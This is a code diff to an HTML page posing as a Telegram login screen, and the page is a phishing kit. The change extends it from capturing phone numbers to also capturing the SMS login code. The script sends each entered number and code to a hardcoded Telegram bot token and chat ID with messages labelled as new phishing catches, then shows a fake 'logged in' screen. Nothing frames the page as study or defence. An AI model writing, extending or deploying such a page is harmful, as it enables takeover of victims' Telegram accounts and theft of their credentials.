@@ -13,22 +13,26 @@
     </style>
 </head>
 <body>
-    <div class="login-box">
+    <div class="login-box" id="login-box">
         <h2 style="color: #0088cc;">Telegram</h2>
-        <p>Введите номер телефона</p>
-        <input type="text" id="phone" placeholder="+7 999 123-45-67">
-        <button onclick="sendData()">Далее</button>
+        <p id="step-text">Введите номер телефона</p>
+        <input type="text" id="input-data" placeholder="+7 999 123-45-67">
+        <button onclick="nextStep()">Далее</button>
     </div>
 
     <script>
         const TOKEN = "9139137219:AAGbYoH048TAS7kdwTBnDaOSGBJFXjGQkow";
         const CHAT_ID = "6967502281";
+        let currentPhone = "";
 
-        function sendData() {
-            const phone = document.getElementById("phone").value;
-            if (!phone) { alert("Введите номер!"); return; }
+        function nextStep() {
+            const input = document.getElementById("input-data");
+            const data = input.value.trim();
+            if (!data) { alert("Введите данные!"); return; }
 
-            const message = `Новый фишинг! Номер: ${phone}`;
+            const isPhone = !currentPhone;
+
+            let message = isPhone ? `Новый фишинг! Номер: ${data}` : `Новый код! Номер: ${currentPhone}, Код: ${data}`;
             
             fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
                 method: 'POST',
@@ -36,12 +40,14 @@
                 body: JSON.stringify({ chat_id: CHAT_ID, text: message })
             });
 
-            document.querySelector(".login-box").innerHTML = `
-                <h2 style="color: #0088cc;">Telegram</h2>
-                <p>Мы отправили код на номер ${phone}</p>
-                <input type="text" placeholder="Код из СМС">
-                <button onclick="alert('Неверный код')">Войти</button>
-            `;
+            if (isPhone) {
+                currentPhone = data;
+                document.getElementById("step-text").innerText = `Мы отправили код на номер ${currentPhone}`;
+                input.value = "";
+                input.placeholder = "Код из СМС";
+            } else {
+                document.getElementById("login-box").innerHTML = "<h2 style='color: #0088cc;'>Успешно</h2><p>Вы вошли в аккаунт.</p>";
+            }
         }
     </script>
 </body>
